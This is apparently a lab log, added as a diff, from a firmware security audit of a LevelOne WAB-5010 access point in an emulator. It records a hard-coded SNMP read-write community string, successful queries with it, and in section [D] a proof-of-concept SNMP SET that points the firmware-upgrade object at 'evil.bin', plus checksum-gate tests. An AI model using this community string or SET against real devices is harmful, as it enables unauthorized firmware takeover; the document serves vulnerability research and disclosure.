@@ -1,0 +1,191 @@
+== [A] agent as started by the vendor init (etc/rc.d/S65sysconfig -> /bin/systemconf --init)
+ 1270 root      9716 S    /var/snmpd -p /var/run/snmpd.pid -c /var/run/snmpd.c
+ 1272 root       792 S    checkapp snmpd 5 0 0 -p /var/run/snmpd.pid -c /var/r
+29854 root      1540 S    sh -c pidof snmpd | wc | awk '{print$2}'
+29858 root      1536 R    pidof snmpd
+[rc=0] 
+sysobjectid .1.3.6.1.4.1.33980.100.1.1.1.1.10
+agentAddress udp:161
+sysservices 72
+rwcommunity a1sev5y7c39k
+rocommunity a1sev5y7c39k
+trapcommunity public
+trap2sink 192.168.188.1
+[rc=0] 
+udp        0      0 0.0.0.0:7001            0.0.0.0:*                           1270/snmpd
+udp        0      0 0.0.0.0:161             0.0.0.0:*                           1270/snmpd
+udp        0      0 0.0.0.0:52427           0.0.0.0:*                           1270/snmpd
+[rc=0] 
+lrwxrwxrwx    1 root     root            19 Jan  8  2020 [1;36m/etc/rc.d/S65sysconfig[0m -> [1;32m../init.d/sysconfig[0m
+start()
+{
+		/etc/init.d/network stop
+		/bin/systemconf --init >/dev/null &
+		/usr/sbin/hostapdog.sh > /dev/null
+		#echo "systemconf has started!"
+}
+
+[rc=0] 
+ls: /proc/mtd: No such file or directory
+ls: /etc/fw_env.config: No such file or directory
+[rc=0] 
+== [B] SNMP requests from the network (host side of the VM namespace)
+# (waited 0 s until the agent answered)
+### GET sysDescr.0 with the standard community 'public'
+TIMEOUT: no response from 127.0.0.1:1161 (v2c, community 'public', get) after 2 tries
+
+[rc=2] 
+rc=0
+### GET sysDescr.0 with the standard community 'private'
+TIMEOUT: no response from 127.0.0.1:1161 (v2c, community 'private', get) after 2 tries
+
+[rc=2] 
+rc=0
+### GET sysDescr.0 + sysObjectID.0 with the community hard-coded in the firmware
+response from 127.0.0.1:1161 SNMPv2 community 'a1sev5y7c39k' error-status=0 (noError) error-index=0
+1.3.6.1.2.1.1.1.0 = STRING: "Linux WAB-5010 4.19.0-21-4kc-malta #1 SMP Debian 4.19.249-2 (2022-06-30) mips"
+1.3.6.1.2.1.1.2.0 = OID: 1.3.6.1.4.1.33980.100.1.1.1.1.10
+
+[rc=0] 
+rc=0
+### SNMPv1, same community
+response from 127.0.0.1:1161 SNMPv1 community 'a1sev5y7c39k' error-status=0 (noError) error-index=0
+1.3.6.1.2.1.1.5.0 = STRING: "WAB-5010"
+
+[rc=0] 
+rc=0
+### vendor objects .100.1.9.1-5.0 (.2 = "Upgrade sw": remote file name, OCTET STRING, writable)
+response from 127.0.0.1:1161 SNMPv2 community 'a1sev5y7c39k' error-status=0 (noError) error-index=0
+1.3.6.1.4.1.33980.100.1.9.1.0 = INTEGER: 1
+1.3.6.1.4.1.33980.100.1.9.2.0 = Hex-STRING: 
+1.3.6.1.4.1.33980.100.1.9.3.0 = INTEGER: 1
+1.3.6.1.4.1.33980.100.1.9.4.0 = INTEGER: 1
+1.3.6.1.4.1.33980.100.1.9.5.0 = IpAddress: 0.0.0.0
+
+[rc=0] 
+rc=0
+### vendor scalars .100.1.1.1.1.{2,19,62}.1: product, firmware version, web user name
+response from 127.0.0.1:1161 SNMPv2 community 'a1sev5y7c39k' error-status=0 (noError) error-index=0
+1.3.6.1.4.1.33980.100.1.1.1.1.2.1 = STRING: "WAB-5010"
+1.3.6.1.4.1.33980.100.1.1.1.1.19.1 = STRING: "LevelOne-WAB-5010-V2-Build20200108101353"
+1.3.6.1.4.1.33980.100.1.1.1.1.62.1 = STRING: "admin"
+
+[rc=0] 
+rc=0
+== [C] lab preparations inside the guest (vendor files are not modified)
+board_name=cus227  (lib/ar71xx.sh:223-224 maps the CUS227 machine string to cus227; the Malta kernel reports no such board)
+[rc=0] 
+/tmp/upgrade.log -> /dev/console   (usr/sbin/sysupgrade.sh:29 writes the upgrade log there)
+[rc=0] 
+watcher: 2 started
+[rc=0] 
+== [D] the attack: ONE SNMP SET (community from the firmware, no account, no session)
+# python3 /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/LevelOne/WAB-5010__B14-22/poc/poc_snmp_upgrade.py -H 127.0.0.1 -p 1161 -v 2c -c a1sev5y7c39k set 1.3.6.1.4.1.33980.100.1.9.2.0=s:evil.bin
+2026-12-28 21:03:30
+response from 127.0.0.1:1161 SNMPv2 community 'a1sev5y7c39k' error-status=0 (noError) error-index=0
+1.3.6.1.4.1.33980.100.1.9.2.0 = STRING: "evil.bin"
+
+[rc=0] 
+rc=0
+2026-12-28 21:03:30
+== [E] observation inside the guest
+t=332s downsw.bin=absent
+t=337s downsw.bin=absent
+t=343s downsw.bin=absent
+t=348s downsw.bin=absent
+t=353s downsw.bin=absent
+t=358s downsw.bin=absent
+t=363s downsw.bin=absent
+t=368s downsw.bin=absent
+t=374s downsw.bin=absent
+t=379s downsw.bin=absent
+t=384s downsw.bin=absent
+t=389s downsw.bin=absent
+t=394s downsw.bin=absent
+t=399s downsw.bin=absent
+t=405s downsw.bin=absent
+t=410s downsw.bin=absent
+t=415s downsw.bin=absent
+t=420s downsw.bin=absent
+t=425s downsw.bin=absent
+t=430s downsw.bin=absent
+t=435s downsw.bin=absent
+t=441s downsw.bin=absent
+t=446s downsw.bin=absent
+t=451s downsw.bin=absent
+t=456s downsw.bin=absent
+t=461s downsw.bin=absent
+t=466s downsw.bin=absent
+t=472s downsw.bin=absent
+t=477s downsw.bin=absent
+t=482s downsw.bin=absent
+t=487s downsw.bin=absent
+t=492s downsw.bin=absent
+t=497s downsw.bin=absent
+t=503s downsw.bin=absent
+t=508s downsw.bin=absent
+t=513s downsw.bin=absent
+t=518s downsw.bin=absent
+t=523s downsw.bin=absent
+t=528s downsw.bin=absent
+t=534s downsw.bin=absent
+t=539s downsw.bin=absent
+t=544s downsw.bin=absent
+t=549s downsw.bin=absent
+t=554s downsw.bin=absent
+t=559s downsw.bin=absent
+t=565s downsw.bin=absent
+t=570s downsw.bin=absent
+t=575s downsw.bin=absent
+t=580s downsw.bin=absent
+t=585s downsw.bin=absent
+t=590s downsw.bin=absent
+t=596s downsw.bin=absent
+t=601s downsw.bin=absent
+t=606s downsw.bin=absent
+t=611s downsw.bin=absent
+t=616s downsw.bin=absent
+t=621s downsw.bin=absent
+t=627s downsw.bin=absent
+t=632s downsw.bin=absent
+t=637s downsw.bin=absent
+md5sum: can't open '/var/downsw.bin': No such file or directory
+cut: /var/downsw.bin: No such file or directory
+ <- header (MD5 hex) of /var/downsw.bin
+3
+ 1270 root      9724 S    /var/snmpd -p /var/run/snmpd.pid -c /var/run
+ 1272 root       792 S    checkapp snmpd 5 0 0 -p /var/run/snmpd.pid -
+[rc=0] 
+== [F] the vendor image gate (sbin/sysupgrade -> lib/upgrade/platform.sh, board cus227) on the downloaded file
+### F1: unmodified environment (QEMU has no /proc/mtd)
+board=cus227
+cat: can't open '/var/downsw.bin': No such file or directory
+cat: can't open '/var/downsw.bin': No such file or directory
+cat: can't open '/var/downsw.bin': No such file or directory
+cat: can't open '/var/downsw.bin': No such file or directory
+dd: can't open '/var/downsw.bin': No such file or directory
+/lab/observe: eval: line 353: can't open /var/downsw.bin: no such file
+ash: ==: argument expected
+Invalid image. Contents do not match checksum (image: calculated:d41d8cd98f00b204e9800998ecf8427e)
+rc=1
+[rc=0] 
+### F2: same function, with a stand-in for the flash read (lib/ar71xx.sh:10-21): the first two bytes of a shipped "firmware" partition are 68 73 ('hs', SquashFS magic)
+cat: can't open '/var/downsw.bin': No such file or directory
+cat: can't open '/var/downsw.bin': No such file or directory
+cat: can't open '/var/downsw.bin': No such file or directory
+cat: can't open '/var/downsw.bin': No such file or directory
+dd: can't open '/var/downsw.bin': No such file or directory
+/lab/observe: eval: line 353: can't open /var/downsw.bin: no such file
+ash: ==: argument expected
+Invalid image. Contents do not match checksum (image: calculated:d41d8cd98f00b204e9800998ecf8427e)
+rc=1
+[rc=0] 
+### F3: one payload byte flipped, header MD5 left untouched (what the check can see)
+cp: can't stat '/var/downsw.bin': No such file or directory
+2047+1 records in
+2047+1 records out
+Invalid image. Contents do not match checksum (image:00000000000000000000000000000000 calculated:bb572ecd277e44c092e3b7c186ed0afa)
+rc=1
+[rc=0] 
+== host-side console log of the VM: 199 lines; serial log: 511 lines
+== console extract written to /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/LevelOne/WAB-5010__B14-22/_work/emu.out/final/console_extract.txt (13 lines)
